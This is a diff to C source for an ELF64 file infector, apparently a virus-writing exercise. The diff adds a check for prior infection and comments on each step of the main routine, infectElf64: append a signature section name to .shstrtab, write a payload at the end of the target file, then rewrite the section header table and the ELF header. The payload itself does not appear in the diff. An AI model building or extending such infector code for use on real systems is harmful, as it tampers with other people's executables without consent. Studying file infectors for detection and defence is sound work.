@@ -40,23 +40,6 @@ static size_t	rewriteHeader(FILE *stream, t_elf64 **info)
 	return (written);
 }
 
-
-// static bool	alreadyInfected(FILE *stream, t_elf64 **info)
-// {
-// 	if (!stream || !*info)
-// 		return (true);
-//
-// 	t_ll *node = (*info)->section_header;
-//
-// 	while (node)
-// 	{
-//
-// 		node = node->next;
-// 	}
-//
-// 	return (false);
-// }
-
 static bool	init_infection(FILE *stream, t_elf64 **info)
 {
 	bool	error = false;
@@ -83,17 +66,26 @@ void	infectElf64(FILE *stream, t_file *file)
 {
 	t_elf64	*st = file->info;
 
+	// Get every information from the file
 	if (!init_infection(stream, &st))
 		goto epilogue;
+	// Check if we have to infect the file
+	else if (checkInfectionElf(stream, &st))
+		goto epilogue;
+	// Add our new section name on the .shstrtab section
 	else if (!appendToshstr(stream, SIGNATURE, &st))
 		goto epilogue;
+	// Write our payload at the end of the file
 	else if (!writePayload(stream, &st))
 		goto epilogue;
+	// Write the updated .shstrtab
 	else if (!rewriteshtab(stream, &st))
 		goto epilogue;
+	// Write the new section header
 	else if (!rewriteHeader(stream, &st))
 		goto epilogue;
 
+	// Destroy every file information gettered
 	epilogue:
 		if (st->program_header)
 			destroyList(&st->program_header);
